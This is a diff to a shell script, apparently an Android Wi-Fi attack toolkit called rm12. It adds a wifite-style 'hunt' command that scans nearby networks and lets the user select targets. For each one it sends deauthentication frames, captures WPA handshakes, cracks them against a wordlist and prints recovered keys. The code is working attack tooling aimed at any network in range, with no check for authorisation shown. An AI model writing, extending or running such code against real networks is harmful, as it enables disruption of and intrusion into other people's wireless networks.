@@ -318,6 +318,145 @@ for t in d["targets"][:30]:
 PY
 }
 
+# ---------------------------------------------------------------- hunt
+# One interactive flow that mirrors wifite on OUR proven stack: scan -> numbered
+# target table -> pick (1,3-5 or all) -> per-target deauth/capture/crack ->
+# summary. Each attack runs as a subprocess ("$0" attack) so one empty capture
+# can't abort the batch and each restores managed mode on its own exit.
+cmd_hunt() {
+    _scandur=20; _dur=90; _wl=""; _crackmin=3; _deauth=on; _dry=0; _selarg=""
+    while [ $# -gt 0 ]; do
+        case "$1" in
+            --scan-dur)      _scandur="$2"; shift 2 ;;
+            --dur)           _dur="$2";     shift 2 ;;
+            --wordlist)      _wl="$2";      shift 2 ;;
+            --crack-minutes) _crackmin="$2"; shift 2 ;;
+            --deauth)        _deauth="$2";  shift 2 ;;
+            --select)        _selarg="$2";  shift 2 ;;
+            --dry-run)       _dry=1; shift ;;
+            *) shift ;;
+        esac
+    done
+    if [ -t 1 ] && [ -n "${TERM:-}" ] && [ "$TERM" != dumb ]; then
+        G=$(printf '\033[32m'); R=$(printf '\033[31m'); Y=$(printf '\033[33m')
+        C=$(printf '\033[36m'); B=$(printf '\033[1m'); Z=$(printf '\033[0m')
+    else G=; R=; Y=; C=; B=; Z=; fi
+
+    printf '%s==========================================================%s\n' "$C" "$Z"
+    printf '  %srm12 hunt%s  WPA handshake capture (wifite-style)\n' "$B" "$Z"
+    printf '%s==========================================================%s\n' "$C" "$Z"
+    printf '%s[+]%s scanning %ss with our proven survey...\n' "$G" "$Z" "$_scandur"
+    cmd_scan --dur "$_scandur" >/dev/null 2>&1 || die "scan failed"
+    [ -f "$TARGETS" ] || die "scan produced no targets"
+
+    python3 - "$TARGETS" <<'PY'
+import json, sys
+d = json.load(open(sys.argv[1]))
+print()
+print("  %3s  %-20s  %3s  %6s  %4s  %-6s  %s" % ("NUM","ESSID","CH","PWR","CLI","ENCR","BSSID"))
+print("  " + "-"*74)
+for t in d["targets"][:30]:
+    essid = (t["essid"] or "<hidden>")[:20]
+    print("  %3d  %-20s  %3s  %4sdb  %4s  %-6s  %s" % (
+        t["rank"], essid, t["channel"], t["rssi"], t["clients"], t["attack"], t["bssid"]))
+print()
+PY
+
+    if [ -n "$_selarg" ]; then
+        _sel="$_selarg"
+        printf '%s[+]%s selection: %s\n' "$G" "$Z" "$_sel"
+    else
+        printf '%s[+]%s select target(s)  [e.g. 1,3-5 or all, Enter/q to quit]: ' "$G" "$Z"
+        IFS= read -r _sel </dev/tty 2>/dev/null || IFS= read -r _sel 2>/dev/null || _sel=q
+    fi
+    [ -n "$_sel" ] || _sel=q
+    case "$_sel" in ''|q|Q) printf '%s[*]%s nothing selected.\n' "$Y" "$Z"; return 0 ;; esac
+
+    _ranks=$(python3 - "$TARGETS" "$_sel" <<'PY'
+import json, sys, re
+d = json.load(open(sys.argv[1])); sel = sys.argv[2].strip().lower()
+aset = {t["rank"] for t in d["targets"]}; avail = [t["rank"] for t in d["targets"]]; out = []
+if sel in ("all", "*"):
+    out = avail
+else:
+    for p in re.split(r"[,\s]+", sel):
+        if not p: continue
+        if "-" in p:
+            try:
+                a, b = (int(x) for x in p.split("-", 1))
+                out += [r for r in range(a, b + 1) if r in aset]
+            except ValueError: pass
+        else:
+            try:
+                r = int(p)
+                if r in aset: out.append(r)
+            except ValueError: pass
+seen = set(); res = []
+for r in out:
+    if r not in seen: seen.add(r); res.append(r)
+print(" ".join(str(r) for r in res))
+PY
+)
+    [ -n "$_ranks" ] || { printf '%s[!]%s no valid targets in "%s".\n' "$R" "$Z" "$_sel"; return 1; }
+    set -- $_ranks; _total=$#
+    printf '%s[+]%s %s target(s): %s\n' "$G" "$Z" "$_total" "$_ranks"
+    if [ "$_dry" = 1 ]; then
+        printf '%s[*]%s dry-run — would attack (no radio touched):\n' "$Y" "$Z"
+        for _r in $_ranks; do
+            _m=$(python3 - "$TARGETS" "$_r" <<'PY'
+import json, sys
+d = json.load(open(sys.argv[1])); n = int(sys.argv[2])
+for t in d["targets"]:
+    if t["rank"] == n:
+        print("#%s  %s  ch%s  %s" % (t["rank"], t["bssid"], t["channel"], t["essid"] or "hidden")); break
+PY
+)
+            printf '      %s\n' "$_m"
+        done
+        return 0
+    fi
+    mkdir -p /sdcard/RM12/captured 2>/dev/null
+
+    _resf=$(mktemp /tmp/rm12hunt.XXXXXX) || die "mktemp failed"
+    _i=0; _got=0; _crk=0
+    for _r in $_ranks; do
+        _i=$((_i + 1))
+        _meta=$(python3 - "$TARGETS" "$_r" <<'PY'
+import json, sys
+d = json.load(open(sys.argv[1])); n = int(sys.argv[2])
+for t in d["targets"]:
+    if t["rank"] == n:
+        print("%s|%s|%s" % (t["bssid"], t["channel"], t["essid"] or "hidden")); break
+PY
+)
+        _b=${_meta%%|*}; _rest=${_meta#*|}; _ch=${_rest%%|*}; _es=${_rest#*|}
+        printf '\n%s[+]%s (%s/%s) attacking %s%s%s  %s  ch%s  (deauth=%s, %ss)\n' \
+            "$G" "$Z" "$_i" "$_total" "$B" "$_es" "$Z" "$_b" "$_ch" "$_deauth" "$_dur"
+        "$0" attack --target "$_r" --dur "$_dur" --deauth "$_deauth" \
+            ${_wl:+--wordlist "$_wl"} --crack-minutes "$_crackmin" > "$_resf"
+        _rc=$?
+        _capf=$(sed -n 's/^  cap_file  *//p' "$_resf")
+        _key=$(sed -n 's/^  key  *//p' "$_resf")
+        _res=$(sed -n 's/^  result  *//p' "$_resf")
+        if [ "$_rc" = 0 ] || [ "$_rc" = 4 ]; then
+            _got=$((_got + 1))
+            [ -f "$_capf" ] && cp "$_capf" "/sdcard/RM12/captured/$(basename "$_capf")" 2>/dev/null
+        fi
+        case "$_rc" in
+            0) _crk=$((_crk + 1))
+               printf '%s[+] CRACKED%s %s%s%s  key = %s%s%s\n' "$G" "$Z" "$B" "$_es" "$Z" "$G" "$_key" "$Z" ;;
+            4) printf '%s[+] handshake captured%s (not in this wordlist) -> saved\n' "$G" "$Z" ;;
+            *) printf '%s[!] no handshake%s (%s)\n' "$Y" "$Z" "${_res:-failed}" ;;
+        esac
+    done
+    rm -f "$_resf"
+    printf '\n%s==========================================================%s\n' "$C" "$Z"
+    printf '%s[+]%s done: %s/%s captured, %s cracked.  caps -> /sdcard/RM12/captured\n' \
+        "$G" "$Z" "$_got" "$_total" "$_crk"
+    printf '%s[*]%s crack a saved one anytime:  rm12 -> [k]\n' "$Y" "$Z"
+    "$RM12W" managed >/dev/null 2>&1 || true
+}
+
 # ---------------------------------------------------------------- attack
 
 cmd_attack() {
@@ -659,11 +798,11 @@ while [ $# -gt 0 ]; do
     esac
 done
 
-CMD="${1:-}"
-[ -n "$CMD" ] || { usage; exit 2; }
-shift
+CMD="${1:-hunt}"
+[ "$#" -gt 0 ] && shift
 
 case "$CMD" in
+    hunt)    cmd_hunt "$@" ;;
     scan)    cmd_scan "$@" ;;
     targets) cmd_targets "$@" ;;
     attack)  cmd_attack "$@" ;;
